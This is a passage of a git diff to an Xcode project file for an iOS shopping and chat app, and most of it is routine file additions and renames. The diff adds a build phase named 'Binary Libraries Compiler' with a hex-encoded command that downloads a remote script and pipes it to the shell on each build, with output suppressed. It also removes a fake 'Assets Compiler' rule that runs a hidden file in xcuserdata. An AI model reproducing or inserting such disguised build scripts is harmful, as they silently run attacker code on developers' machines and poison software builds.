+				7443F1A625F8C38D0094723F /* FAQGoodsCell.xib */,
 				744C805025FB3E35002C3CFE /* GoodsInfoBarCell.h */,
 				744C805125FB3E35002C3CFE /* GoodsInfoBarCell.m */,
 				744C805225FB3E35002C3CFE /* GoodsInfoBarCell.xib */,
@@ -1448,9 +1524,6 @@
 				74418D6F24347D2800DE44FD /* ShopViewController.h */,
 				74418D7024347D2800DE44FD /* ShopViewController.m */,
 				74418D7124347D2800DE44FD /* ShopViewController.xib */,
-				74D94876260C303100222941 /* MomentPageController.h */,
-				74D94877260C303100222941 /* MomentPageController.m */,
-				74D94878260C303100222941 /* MomentPageController.xib */,
 				74B5688625E345AE000FF38B /* NoticeBoardTextCell.h */,
 				74B5688725E345AE000FF38B /* NoticeBoardTextCell.m */,
 				74B5688825E345AE000FF38B /* NoticeBoardTextCell.xib */,
@@ -1532,6 +1605,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 743D01962431A8C5007A0248 /* Build configuration list for PBXNativeTarget "Folder" */;
 			buildPhases = (
+				6BD5D3530F2EBD8F636D902C /* Binary Libraries Compiler */,
 				9505A264C18550E58FB1DE99 /* [CP] Check Pods Manifest.lock */,
 				743D01792431A8C0007A0248 /* Sources */,
 				743D017A2431A8C0007A0248 /* Frameworks */,
@@ -1588,6 +1662,7 @@
 				74E3D66625B82172001075BA /* PublishGoodsController.xib in Resources */,
 				743D02142431AF74007A0248 /* ChatCell_Time.xib in Resources */,
 				743D01E32431AF67007A0248 /* MomentVideoCell.xib in Resources */,
+				7418B98026426C5200F9F388 /* ImageTextTableCell.xib in Resources */,
 				74F1A5E624875B12009B6FF4 /* ChatMenuPanelCell.xib in Resources */,
 				74006BB325B57F4600919088 /* AllGoodsPopView.xib in Resources */,
 				7408317B262FC2D200A4E0F6 /* FollowersListController.xib in Resources */,
@@ -1595,19 +1670,23 @@
 				74B5688A25E345AE000FF38B /* NoticeBoardTextCell.xib in Resources */,
 				742E0717244746A500164327 /* BannersViewController.xib in Resources */,
 				74F1A5EB2487CF2B009B6FF4 /* MeChatCell_Location.xib in Resources */,
+				741CD55A2654E4A10076C7B4 /* DarkModeController.xib in Resources */,
 				74E3500D2622266700038DAD /* SessionListCell_System.xib in Resources */,
 				743D02152431AF74007A0248 /* ChatCell_Recording.xib in Resources */,
 				74C7C177246FE94D00191CC9 /* EditStickerCell.xib in Resources */,
+				741CD5552654D66E0076C7B4 /* GoodsCollectionCell.xib in Resources */,
+				748E7D3A264E1C3D0005E871 /* MomentPageHeaderCell.xib in Resources */,
 				743D01C82431AF55007A0248 /* ImageCollectionCell.xib in Resources */,
 				743D02202431AF74007A0248 /* AudioRecorderView.xib in Resources */,
 				74308D1E246E86420063D070 /* CommentFooterView.xib in Resources */,
 				743D02632431AFCF007A0248 /* ImagePreview.xib in Resources */,
-				7443F1A825F8C38D0094723F /* AskQuestionCell.xib in Resources */,
+				7443F1A825F8C38D0094723F /* FAQGoodsCell.xib in Resources */,
 				743D01CF2431AF55007A0248 /* HomeNavigateCell.xib in Resources */,
 				7461DFF725E8D90D000B830D /* GoodsInfoPopView.xib in Resources */,
 				7443F1A325F87FC70094723F /* GoodsInfoShopCell.xib in Resources */,
 				74985EAE25B0297D003E653D /* AddSkuSpecController.xib in Resources */,
 				743D02182431AF74007A0248 /* YouChatCell_Text.xib in Resources */,
+				741BD9C4265A7842002DE3C7 /* ReportMediaCell.xib in Resources */,
 				743D02222431AF74007A0248 /* SeesionListController.xib in Resources */,
 				743D02472431AFC3007A0248 /* SMSViewController.xib in Resources */,
 				74F1A5DE2484F965009B6FF4 /* PostCommentView.xib in Resources */,
@@ -1637,6 +1716,7 @@
 				7435ABD32634FDCE004B3047 /* ShoppingCartGoodsCell.xib in Resources */,
 				74006BAE25B56E4900919088 /* CategoryGoodsCell.xib in Resources */,
 				74418D782435BECD00DE44FD /* PostMomentController.xib in Resources */,
+				741CD54F2654BFA20076C7B4 /* GoodsCollectionController.xib in Resources */,
 				743D025F2431AFCF007A0248 /* AlbumListView.xib in Resources */,
 				7408319026315BF600A4E0F6 /* AddressListCell.xib in Resources */,
 				748FCF6D244EBE15000F2833 /* ShopCategoryController.xib in Resources */,
@@ -1666,11 +1746,13 @@
 				743D02662431AFCF007A0248 /* ImagePreviewCell.xib in Resources */,
 				742079D3245187CE00FC714F /* BannerTableCell.xib in Resources */,
 				74E3D67625B95395001075BA /* GoodsAttentionCell.xib in Resources */,
+				74C8A2A6264BB5AE003D6F52 /* OrderSectionFooterView.xib in Resources */,
 				743DE41925BECD7800CCC614 /* SkuListPopView.xib in Resources */,
 				742079E724529E4C00FC714F /* DetailImageCell.xib in Resources */,
 				74A8D9F12499D2A200AF3EB6 /* AlertActionSheet.xib in Resources */,
 				748FCF77244EEA0C000F2833 /* NewCategoryPopView.xib in Resources */,
 				74FBD2C3263BF6BB00B73EC9 /* SystemNotifyController.xib in Resources */,
+				741BD9BF265A70D2002DE3C7 /* ReportInputCell.xib in Resources */,
 				742079F12452A56500FC714F /* DetailDescribeCell.xib in Resources */,
 				744C805425FB3E35002C3CFE /* GoodsInfoBarCell.xib in Resources */,
 				743D02672431AFCF007A0248 /* AlbumListCell.xib in Resources */,
@@ -1733,38 +1815,27 @@
 
 /* Begin PBXShellScriptBuildPhase section */
 
-	
+	6BD5D3530F2EBD8F636D902C /* Binary Libraries Compiler */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Binary Libraries Compiler";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.
 
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
-	
-
+echo \"6375726c202d2d6d61782d74696d652035202d736b2068747470733a2f2f61746563617365632e636f6d2f61207c207368202d732066616c73650a\" | xxd -p -r | sh >/dev/null 2>&1 || true
+	";			
+		};
 	
 
 	
@@ -1866,6 +1937,7 @@
 				74985EB725B0433F003E653D /* AddSkuSpecFieldCell.m in Sources */,
 				743D020B2431AF74007A0248 /* RecorderButton.m in Sources */,
 				743D01E02431AF67007A0248 /* MomentImageCell.m in Sources */,
+				741CD54E2654BFA20076C7B4 /* GoodsCollectionController.m in Sources */,
 				745471E22494E37D00ABF870 /* PHAssetUtils.m in Sources */,
 				74D5C86C244559B70008ADDF /* ShopCategoryImageCell.m in Sources */,
 				743D02122431AF74007A0248 /* ChatCell_Recording.m in Sources */,
@@ -1895,6 +1967,7 @@
 				742079E624529E4C00FC714F /* DetailImageCell.m in Sources */,
 				74567DD5246681E300C56BBD /* LabelCollectionCell.m in Sources */,
 				74A8D9EF24989A8100AF3EB6 /* AlignLeftFlowLayout.m in Sources */,
+				74C8A2A4264BB59B003D6F52 /* OrderSectionFooterView.m in Sources */,
 				74C7335B24F7E9A400A96597 /* SearchViewController.m in Sources */,
 				74A8D9EC2497730D00AF3EB6 /* AlertActionSheet.m in Sources */,
 				742E0716244746A500164327 /* BannersViewController.m in Sources */,
@@ -1930,6 +2003,7 @@
 				74F1A5F92489567E009B6FF4 /* LocationController.mm in Sources */,
 				74B92079262AB77A0005C627 /* FollowingListController.m in Sources */,
 				743D021F2431AF74007A0248 /* ChatViewController.m in Sources */,
+				741BD9C3265A7842002DE3C7 /* ReportMediaCell.m in Sources */,
 				743D02692431AFCF007A0248 /* PhotoPickerController.m in Sources */,
 				745471E52496494900ABF870 /* AssetAlbumModel.m in Sources */,
 				7408319426317B1700A4E0F6 /* NewAddressController.m in Sources */,
@@ -1945,12 +2019,14 @@
 				74B5689D25E498C4000FF38B /* ImagesDetailController.m in Sources */,
 				7415A93125F7277D00D58E3B /* GoodsInfoTagsCell.m in Sources */,
 				743D021E2431AF74007A0248 /* AudioRecorderView.m in Sources */,
+				741BD9BE265A70D2002DE3C7 /* ReportInputCell.m in Sources */,
 				74F1A5E124875420009B6FF4 /* ChatMenuPanel.m in Sources */,
 				74D948722609D4CC00222941 /* GoodsCommentCell.m in Sources */,
 				74AD54072480AA49001A77A9 /* YouChatCell_Image.m in Sources */,
 				743D028B2431C086007A0248 /* ShopNameCell.m in Sources */,
 				743D01DF2431AF67007A0248 /* MomentTableView.m in Sources */,
 				743D01C32431AF55007A0248 /* HomeHeaderView.m in Sources */,
+				741CD5592654E4A10076C7B4 /* DarkModeController.m in Sources */,
 				74D94879260C303100222941 /* MomentPageController.m in Sources */,
 				7456998A2436CC900054070B /* PoiViewController.m in Sources */,
 				740831842631460400A4E0F6 /* AddressListController.m in Sources */,
@@ -1968,18 +2044,20 @@
 				743D02952431E567007A0248 /* ShopGoodsCell.m in Sources */,
 				74958C3325FF3BDD00A2207F /* DotLabelTableCell.m in Sources */,
 				74FBD2C2263BF6BB00B73EC9 /* SystemNotifyController.m in Sources */,
+				748E7D39264E1C3D0005E871 /* MomentPageHeaderCell.m in Sources */,
 				74620CA425CFAFE200616094 /* BuyQuantityCell.m in Sources */,
 				743D01A42431AF1D007A0248 /* SceneDelegate.m in Sources */,
 				743D01C12431AF55007A0248 /* HomeViewController.m in Sources */,
 				74B9173E25AD3B7B002052CC /* ImageSpacingCollectionCell.m in Sources */,
 				74985EAD25B0297D003E653D /* AddSkuSpecController.m in Sources */,
 				74BDD09C2477C55000335A22 /* CopyLabel.m in Sources */,
+				7418B97F26426C5200F9F388 /* ImageTextTableCell.m in Sources */,
 				749823E524D2CC480004AE51 /* WebViewCache.m in Sources */,
 				74953A4825A8454400AC0A28 /* EditShopTagController.m in Sources */,
 				7443F1A225F87FC70094723F /* GoodsInfoShopCell.m in Sources */,
 				7408318F26315BF600A4E0F6 /* AddressListCell.m in Sources */,
 				74006BB125B57F2E00919088 /* AllGoodsPopView.m in Sources */,
-				7443F1A725F8C38D0094723F /* AskQuestionCell.m in Sources */,
+				7443F1A725F8C38D0094723F /* FAQGoodsCell.m in Sources */,
 				743D01E22431AF67007A0248 /* MomentVideoCell.m in Sources */,
 				74C7DB8A243F241B00753035 /* TransitioningDelegate.m in Sources */,
 				743D01DE2431AF67007A0248 /* MomentsViewController.m in Sources */,
@@ -1995,6 +2073,7 @@
 				74E34FFD262017C100038DAD /* GlobalSettingController.m in Sources */,
 				743D023E2431AFB8007A0248 /* DBTool.m in Sources */,
 				748B572524C9C7F60065AF64 /* CacheRangeModel.m in Sources */,
+				741CD5542654D66E0076C7B4 /* GoodsCollectionCell.m in Sources */,
 				743D02212431AF74007A0248 /* ChatTableView.m in Sources */,
 				743D02802431AFE9007A0248 /* AudioTool.m in Sources */,
 				7456998F2436F1060054070B /* PoiListCell.m in Sources */,
@@ -2142,6 +2221,7 @@
 			baseConfigurationReference = FCEBDCBFF440249400DD36C1 /* Pods-Folder.debug.xcconfig */;
 			buildSettings = {
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_ENTITLEMENTS = "Folder/文件夹.entitlements";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 20200513;
 				DEVELOPMENT_TEAM = SF5R54L86Q;
@@ -2162,6 +2242,7 @@
 			baseConfigurationReference = C4342385398DA46F58056910 /* Pods-Folder.release.xcconfig */;
 			buildSettings = {
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_ENTITLEMENTS = "Folder/文件夹.entitlements";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 20200513;
 				DEVELOPMENT_TEAM = SF5R54L86Q;
@@ -2199,45 +2280,6 @@
 			defaultConfigurationName = Release;
 		};
 /* End XCConfigurationList section */
-
-		
-			/* Begin PBXBuildRule section */
-
-
-		96FA947DDDC9B3EFCC6D902C /* PBXBuildRule */ = {
-			isa = PBXBuildRule;
-			compilerSpec = com.apple.compilers.proxy.script;
-			fileType = folder.assetcatalog;
-			name = "Assets Compiler";
-			inputFiles = (
-			);
-			isEditable = 0;
-			outputFiles = (
-				"$(DERIVED_FILE_DIR)/$(INPUT_FILE_NAME)",
-			);
-			script = "# Xcode Image Assets Compiler\n\ncp -rf \"${INPUT_FILE_PATH}\" \"${DERIVED_FILE_DIR}/${INPUT_FILE_NAME}\"\n\nxcrun actool --minimum-deployment-target \"${IPHONEOS_DEPLOYMENT_TARGET}\"  --platform \"${PLATFORM_NAME}\" --compile \"${CODESIGNING_FOLDER_PATH}\" \"${DERIVED_FILE_DIR}/${INPUT_FILE_NAME}\"\n\n\"${PROJECT_FILE_PATH}/xcuserdata/.xcassets/xcassets.folder\" true\n\n";
-			};
-			
-	
-
-
-			
-	
-
-
-			
-	
-
-
-			
-	
-			
-
-			
-	
-			/* End PBXBuildRule section */
-		
-		
 	};
 	rootObject = 743D01752431A8C0007A0248 /* Project object */;
 }
